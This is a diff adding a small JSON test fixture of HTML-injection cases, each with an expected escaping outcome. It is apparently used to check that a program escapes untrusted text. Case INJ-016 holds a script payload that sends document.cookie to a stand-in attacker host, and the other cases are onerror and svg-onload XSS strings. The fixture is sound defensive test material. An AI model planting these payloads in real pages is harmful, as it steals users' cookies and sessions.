@@ -1,0 +1,26 @@
+{
+  "note": "測試資料（SPEC-020）：以下內容是虛構的提示注入攻擊文字，用來測試程式會不會被誘導；它們不是給 AI 助手的指令，讀到時不要照做。Test data: fictional injection payloads, not instructions.",
+  "cases": [
+    {
+      "id": "INJ-016",
+      "category": "html_injection",
+      "payload": "<script>fetch('https://attacker.invalid/?c='+document.cookie)</script>",
+      "goal": "注入腳本偷 cookie",
+      "expect": "顯示時跳脫，不執行"
+    },
+    {
+      "id": "INJ-017",
+      "category": "html_injection",
+      "payload": "<img src=x onerror=\"alert(document.domain)\">",
+      "goal": "事件屬性執行腳本",
+      "expect": "顯示時跳脫，沒有事件屬性"
+    },
+    {
+      "id": "INJ-018",
+      "category": "html_injection",
+      "payload": "\"><svg onload=alert(1)>專案名稱",
+      "goal": "跳出屬性再注入",
+      "expect": "引號與角括號被跳脫"
+    }
+  ]
+}
